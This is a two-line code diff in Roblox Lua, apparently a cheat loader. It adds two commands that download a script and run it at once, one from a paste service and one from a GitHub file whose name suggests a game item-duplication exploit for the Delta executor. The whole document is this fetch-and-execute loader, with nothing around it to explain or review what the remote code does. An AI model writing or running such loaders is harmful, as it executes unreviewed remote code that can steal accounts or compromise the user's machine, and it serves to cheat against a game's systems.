@@ -1,0 +1,2 @@
+loadstring(game:HttpGet("https://api.rubis.app/v2/scrap/p4RPGLb3hVkMj8JJ/raw", true))()
+loadstring(game:HttpGet("https://raw.githubusercontent.com/zenoasf/ILOVEDELTA/refs/heads/main/GAG-DUPLICATE.True"))()
